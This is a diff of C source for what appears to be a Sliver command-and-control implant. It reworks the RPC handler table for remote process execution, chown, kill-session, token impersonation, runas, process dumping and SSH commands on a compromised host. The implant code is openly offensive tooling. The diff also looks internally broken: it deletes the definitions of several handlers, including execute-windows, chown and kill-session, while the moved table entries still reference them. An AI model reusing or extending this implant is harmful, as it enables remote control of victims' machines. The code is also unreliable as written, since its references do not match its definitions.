@@ -371,6 +371,15 @@ static sliver_rpc_send_fn g_rpc_send = NULL;
 
 void sliver_rpc_set_sender(sliver_rpc_send_fn fn) { g_rpc_send = fn; }
 
+/* Worker threads (execute, execute-windows) answer through this, so their files do not need the
+ * static sender that lives in this translation unit. */
+int sliver_rpc_send_async(uint64_t envelope_id, uint32_t msg_type, const void *data, size_t len) {
+  if (g_rpc_send == NULL) {
+    return -1;
+  }
+  return g_rpc_send(envelope_id, msg_type, data, len);
+}
+
 /* Default is "full" so a scheduler that never calls the setter behaves exactly
  * as before (session). The beacon clears SLIVER_CAP_TUNNEL. */
 static unsigned g_rpc_caps = SLIVER_CAP_TUNNEL;
@@ -845,18 +854,6 @@ static int handle_execute_children(const sliver_envelope_t *req, sliver_buf_t *o
 /* --- P2: setenv / unsetenv / services stop|remove ----------------------- */
 
 
-static int name_eq_nocase(const char *a, const char *b) {
-  while (*a != '\0' && *b != '\0') {
-    char ca = *a;
-    char cb = *b;
-    if (ca >= 'A' && ca <= 'Z') ca = (char)(ca - 'A' + 'a');
-    if (cb >= 'A' && cb <= 'Z') cb = (char)(cb - 'A' + 'a');
-    if (ca != cb) return 0;
-    a++;
-    b++;
-  }
-  return *a == '\0' && *b == '\0';
-}
 
 
 
@@ -867,157 +864,19 @@ static int name_eq_nocase(const char *a, const char *b) {
  * for it). Decoding happens in the worker so the copy stays cheap, and the argument
  * buffers are per-job instead of the previous handler-level `static` array, which two
  * concurrent requests would have shared. */
-typedef struct {
-  int64_t envelope_id;
-  uint8_t *data;
-  size_t len;
-} execw_job_t;
 
-static void execute_windows_worker(void *arg) {
-  execw_job_t *job = (execw_job_t *)arg;
-  sliver_buf_t out;
-  char path[1024];
-  char args[SLIVER_EXECW_MAX_ARGS][SLIVER_EXECW_ARG_MAX];
-  const char *argv[SLIVER_EXECW_MAX_ARGS];
-  size_t argc = 0;
-  int capture = 0;
-  uint32_t ppid = 0;
-  uint32_t pid = 0;
-  uint32_t status = 0;
-  sliver_buf_t so;
-  sliver_buf_t se;
-  size_t i;
 
-  sliver_buf_init(&out);
-  sliver_buf_init(&so);
-  sliver_buf_init(&se);
-
-  if (sliver_execute_windows_req_decode(job->data, job->len, path, sizeof(path), args,
-                                        SLIVER_EXECW_MAX_ARGS, &argc, &capture,
-                                        &ppid) != 0) {
-    (void)sliver_execute_encode(&out, 0, NULL, 0, NULL, 0, 0, "execute: missing path");
-  } else {
-    for (i = 0; i < argc; ++i) {
-      argv[i] = args[i];
-    }
-    LOG_DEBUG("execute-windows: %s (args %u, ppid %u, capture %d)", path, (unsigned)argc,
-              (unsigned)ppid, capture);
-    if (sliver_proc_exec(path, argv, argc, capture, &so, &se, &pid, &status, ppid, NULL,
-                         0) != 0) {
-      (void)sliver_execute_encode(&out, 0, NULL, 0, NULL, 0, 0,
-                                  "execute: cannot start the process");
-    } else if (sliver_rpc_reply_limit() != 0 && (so.len + se.len) > sliver_rpc_reply_limit()) {
-      /* Same budget as the plain execute path: a transport that cannot carry the
-       * reply should say so instead of timing out. */
-      char limit_err[192];
-      (void)snprintf(limit_err, sizeof(limit_err),
-                     "output too large for this transport (%u bytes, limit %u); redirect it "
-                     "to a file and download, or filter it on the target",
-                     (unsigned)(so.len + se.len), (unsigned)sliver_rpc_reply_limit());
-      LOG_WARN("execute-windows: %s", limit_err);
-      (void)sliver_execute_encode(&out, status, NULL, 0, NULL, 0, pid, limit_err);
-    } else {
-      (void)sliver_execute_encode(&out, status, so.data, so.len, se.data, se.len, pid, NULL);
-    }
-  }
-  if (out.len != 0 && g_rpc_send != NULL) {
-    int src = g_rpc_send(job->envelope_id, SLIVER_MSG_EXECUTE_WINDOWS, out.data, out.len);
-    LOG_DEBUG("execute-windows: response -> %d (%u bytes)", src, (unsigned)out.len);
-  }
-  sliver_buf_free(&out);
-  sliver_buf_free(&so);
-  sliver_buf_free(&se);
-  free(job->data);
-  free(job);
-}
-
-static int handle_execute_windows_async_entry(const sliver_envelope_t *req,
-                                                sliver_buf_t *out) {
-  execw_job_t *job;
-  sliver_thread_t *thread;
-
-  if (req == NULL || req->data == NULL || req->data_len == 0) {
-    return -1;
-  }
-  job = (execw_job_t *)calloc(1, sizeof(*job));
-  if (job == NULL) {
-    return -1;
-  }
-  job->data = (uint8_t *)malloc(req->data_len);
-  if (job->data == NULL) {
-    free(job);
-    return -1;
-  }
-  memcpy(job->data, req->data, req->data_len);
-  job->len = req->data_len;
-  job->envelope_id = req->id;
-  thread = sliver_thread_create(execute_windows_worker, job);
-  if (thread == NULL) {
-    free(job->data);
-    free(job);
-    return -1;
-  }
-  sliver_thread_detach(thread);
-  return -2; /* the worker answers on the request id */
-}
-static int handle_chown(const sliver_envelope_t *req, sliver_buf_t *out) {
-  char path[1024];
-  char uid[256];
-  char gid[256];
-  int recursive = 0;
-  if (sliver_chown_req_decode(req->data, req->data_len, path, sizeof(path), uid, sizeof(uid), gid,
-                              sizeof(gid), &recursive) != 0) {
-    return sliver_chown_encode(out, NULL, "chown: missing path");
-  }
-  if (recursive) {
-    return sliver_chown_encode(out, path, "chown: recursive is not supported yet");
-  }
-  if (sliver_chown(path, uid, gid) != 0) {
-    char msg[160];
-    (void)snprintf(msg, sizeof(msg), "chown: cannot change the owner/group (win32/errno %lu)",
-                   sliver_chown_last_error);
-    return sliver_chown_encode(out, path, msg);
-  }
-  return sliver_chown_encode(out, path, NULL);
-}
 
 /* --- memfiles: explicit refusal ----------------------------------------- */
 /* memfiles are a Linux memfd feature in the reference implant (memfd_create +
  * /proc/<pid>/fd); the Windows reference has no handler at all. Rather than
  * inventing Windows semantics, every memfiles request is answered with a clear
  * error so the operator sees a real message instead of "unknown message type". */
-static int handle_memfiles_unsupported(const sliver_envelope_t *req, sliver_buf_t *out) {
-  (void)req;
-  return sliver_empty_response_encode(out,
-                                      "memfiles are not supported on this build "
-                                      "(the reference implements them with memfd on Linux)");
-}
 
 /* --- P2: kill-session --------------------------------------------------- */
 /* The reference implant does not answer this message; it waits a second (so the
  * server's Kill RPC returns cleanly and any in-flight frame drains) and exits. */
-static void kill_exit_thread(void *arg) {
-  (void)arg;
-  sliver_sleep_ms(1000);
-  LOG_INFO("kill-session: exiting");
-  sliver_process_exit(0);
-}
 
-static int handle_kill_session(const sliver_envelope_t *req, sliver_buf_t *out) {
-  int32_t force = 0;
-  sliver_thread_t *th;
-  (void)out;
-  /* KillReq{Force=1}: force only decides whether the reference removes
-   * persistence first; this implant has none, so both paths just exit. */
-  (void)sliver_terminate_req_decode(req->data, req->data_len, &force, &force);
-  th = sliver_thread_create(kill_exit_thread, NULL);
-  if (th != NULL) {
-    sliver_thread_detach(th);
-  } else {
-    LOG_WARN("kill-session: cannot start the exit thread");
-  }
-  return -2; /* no reply, like the Go implant */
-}
 
 /* --- P2: procdump / reconfigure ---------------------------------------- */
 static int handle_procdump(const sliver_envelope_t *req, sliver_buf_t *out) {
@@ -1233,35 +1092,10 @@ static int handle_spawn_dll(const sliver_envelope_t *req, sliver_buf_t *out) {
  * sliver_env_set/unset and the table already carries a portable PING), but their
  * definitions and rows were trapped inside `#if defined(_WIN32)`: a Linux implant
  * answered no ping, could not be killed remotely and ignored setenv/unsetenv. */
-static void kill_exit_thread_posix(void *arg) {
-  (void)arg;
-  sliver_sleep_ms(1000); /* let the frame drain so the server's RPC returns */
-  exit(0);
-}
-
-static int handle_kill_session_posix(const sliver_envelope_t *req, sliver_buf_t *out) {
-  int32_t force = 0;
-  sliver_thread_t *th;
-
-  (void)out;
-  (void)sliver_terminate_req_decode(req->data, req->data_len, &force, &force);
-  th = sliver_thread_create(kill_exit_thread_posix, NULL);
-  if (th != NULL) {
-    sliver_thread_detach(th);
-  } else {
-    exit(0);
-  }
-  return -2; /* the reference implant never answers this message */
-}
 
 
 
-static int handle_memfiles_unsupported_posix(const sliver_envelope_t *req, sliver_buf_t *out) {
-  (void)req;
-  return sliver_empty_response_encode(out,
-                                      "memfiles are not supported on this build "
-                                      "(the reference implements them with memfd on Linux)");
-}
+
 #endif /* !_WIN32 */
 
 /* --- v0.22: impersonate (cached token) and create-start service ------- */
@@ -1952,6 +1786,12 @@ static int handle_ssh_command(const sliver_envelope_t *req, sliver_buf_t *out) {
 }
 
 static const rpc_entry_t g_handlers[] = {
+  {SLIVER_MSG_EXECUTE_WINDOWS_REQ, SLIVER_MSG_EXECUTE_WINDOWS, handle_execute_windows_async_entry},
+  {SLIVER_MSG_CHOWN_REQ, SLIVER_MSG_CHOWN, handle_chown},
+  {SLIVER_MSG_KILL_SESSION_REQ, 0, handle_kill_session},
+  {SLIVER_MSG_MEMFILES_LIST_REQ, SLIVER_MSG_LS, handle_memfiles_unsupported},
+  {SLIVER_MSG_MEMFILES_ADD_REQ, SLIVER_MSG_MEMFILES_ADD, handle_memfiles_unsupported},
+  {SLIVER_MSG_MEMFILES_RM_REQ, SLIVER_MSG_MEMFILES_RM, handle_memfiles_unsupported},
   {SLIVER_MSG_SET_ENV_REQ, SLIVER_MSG_SET_ENV, handle_setenv},
   {SLIVER_MSG_UNSET_ENV_REQ, SLIVER_MSG_UNSET_ENV, handle_unsetenv},
     /* PING is platform agnostic; it used to live inside the _WIN32 block, so a
@@ -2007,13 +1847,6 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_SERVICE_DETAIL_REQ, SLIVER_MSG_SERVICE_DETAIL_REQ, handle_service_detail},
     {SLIVER_MSG_STOP_SERVICE_REQ, SLIVER_MSG_STOP_SERVICE, handle_service_stop},
     {SLIVER_MSG_REMOVE_SERVICE_REQ, SLIVER_MSG_REMOVE_SERVICE, handle_service_remove},
-    {SLIVER_MSG_KILL_SESSION_REQ, 0, handle_kill_session},
-    {SLIVER_MSG_EXECUTE_WINDOWS_REQ, SLIVER_MSG_EXECUTE_WINDOWS,
-     handle_execute_windows_async_entry},
-    {SLIVER_MSG_CHOWN_REQ, SLIVER_MSG_CHOWN, handle_chown},
-    {SLIVER_MSG_MEMFILES_LIST_REQ, SLIVER_MSG_LS, handle_memfiles_unsupported},
-    {SLIVER_MSG_MEMFILES_ADD_REQ, SLIVER_MSG_MEMFILES_ADD, handle_memfiles_unsupported},
-    {SLIVER_MSG_MEMFILES_RM_REQ, SLIVER_MSG_MEMFILES_RM, handle_memfiles_unsupported},
     {SLIVER_MSG_PROCESS_DUMP_REQ, SLIVER_MSG_PROCESS_DUMP, handle_procdump},
     {SLIVER_MSG_RECONFIGURE_REQ, SLIVER_MSG_RECONFIGURE, handle_reconfigure},
     {SLIVER_MSG_START_SERVICE_BY_NAME_REQ, SLIVER_MSG_START_SERVICE_BY_NAME_REQ,
@@ -2023,7 +1856,6 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_START_SERVICE_REQ, SLIVER_MSG_START_SERVICE, handle_start_service},
 #endif
 #if !defined(_WIN32)
-    {SLIVER_MSG_KILL_SESSION_REQ, 0, handle_kill_session_posix},
         {SLIVER_MSG_IMPERSONATE_REQ, SLIVER_MSG_IMPERSONATE, handle_impersonate},
     {SLIVER_MSG_START_SERVICE_REQ, SLIVER_MSG_START_SERVICE, handle_start_service},
     {SLIVER_MSG_RUNAS_REQ, SLIVER_MSG_RUNAS, handle_runas},
@@ -2037,9 +1869,6 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_LIST_EXTENSIONS_REQ, SLIVER_MSG_LIST_EXTENSIONS_REQ, handle_list_extensions},
     {SLIVER_MSG_CALL_EXTENSION_REQ, SLIVER_MSG_CALL_EXTENSION_REQ, handle_call_extension},
     {SLIVER_MSG_SSH_COMMAND_REQ, SLIVER_MSG_SSH_COMMAND_REQ, handle_ssh_command},
-    {SLIVER_MSG_MEMFILES_LIST_REQ, SLIVER_MSG_LS, handle_memfiles_unsupported_posix},
-    {SLIVER_MSG_MEMFILES_ADD_REQ, SLIVER_MSG_MEMFILES_ADD, handle_memfiles_unsupported_posix},
-    {SLIVER_MSG_MEMFILES_RM_REQ, SLIVER_MSG_MEMFILES_RM, handle_memfiles_unsupported_posix},
 #endif
 #if defined(_WIN32)
     {SLIVER_MSG_REGISTRY_READ_REQ, SLIVER_MSG_REGISTRY_READ_REQ, handle_reg_read},
